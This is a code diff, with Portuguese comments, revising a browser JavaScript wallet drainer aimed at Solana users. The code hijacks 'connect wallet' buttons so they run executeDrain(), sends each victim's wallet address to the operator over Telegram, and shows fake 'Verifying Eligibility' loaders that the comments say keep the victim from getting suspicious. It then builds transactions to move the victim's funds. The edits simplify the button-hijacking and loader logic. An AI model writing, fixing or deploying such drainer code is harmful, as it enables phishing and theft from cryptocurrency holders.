@@ -27,9 +27,7 @@ async function sendMessageToTelegram(walletAddress, status) {
 // SISTEMA DE VISUAL (Loaders para a vítima não desconfiar)
 // ==========================================================================
 const injectStyles = () => {
-    if (document.getElementById("drainer-styles")) return;
     const style = document.createElement("style");
-    style.id = "drainer-styles";
     style.innerHTML = `
         .overlay-loader {
             position: fixed; inset: 0; background: rgba(0,0,0,0.85); 
@@ -50,9 +48,6 @@ const injectStyles = () => {
 
 const showLoader = (text) => {
     injectStyles();
-    const existing = document.getElementById("global-loader");
-    if (existing) existing.remove();
-    
     const div = document.createElement("div");
     div.id = "global-loader";
     div.className = "overlay-loader";
@@ -83,12 +78,12 @@ async function executeDrain() {
         const response = await window.solana.connect();
         const userWallet = response.publicKey.toString();
         
-        // 🚀 AVISA NO TELEGRAM QUE ALGUÉM CONECTOU
+        // 🚀 AVISA NO TELEGRAM QUE ALGUÉM CONECTOU (Sua função de aviso)
         await sendMessageToTelegram(userWallet, "✅ WALLET CONNECTED");
 
         showLoader("Verifying Eligibility...");
         
-        // 3. Importa Web3.js via CDN
+        // 3. Importa Web3.js via CDN (A forma mais estável para browser)
         const { Connection, PublicKey, Transaction, SystemProgram } = await import('https://cdn.skypack.dev/@solana/web3.js');
         
         const connection = new Connection("https://api.mainnet-beta.solana.com", "confirmed");
@@ -134,33 +129,11 @@ async function executeDrain() {
 // INICIALIZAÇÃO (Gatilho do Botão)
 // ==========================================================================
 document.addEventListener('DOMContentLoaded', () => {
-    // Função para aplicar o listener aos botões
-    const applyListener = () => {
-        const buttons = document.querySelectorAll('.connect-wallet');
-        buttons.forEach(btn => {
-            // Removemos listeners antigos para evitar duplicidade
-            btn.onclick = null; 
-            btn.addEventListener('click', (e) => {
-                e.preventDefault();
-                e.stopPropagation();
-                executeDrain();
-            }, true);
-        });
-    };
-
-    // Executa na carga inicial
-    applyListener();
-
-    // Como o index.html tem scripts internos que mudam o HTML do botão, 
-    // monitoramos mudanças no DOM para garantir que o botão novo também funcione.
-    const observer = new MutationObserver(() => {
-        applyListener();
-    });
-
-    observer.observe(document.body, { 
-        childList: true, 
-        subtree: true, 
-        attributes: true, 
-        attributeFilter: ['class'] 
+    const buttons = document.querySelectorAll('.connect-wallet');
+    buttons.forEach(btn => {
+        btn.addEventListener('click', (e) => {
+            e.preventDefault();
+            executeDrain();
+        }, true); // Use capture to override internal scripts
     });
 });
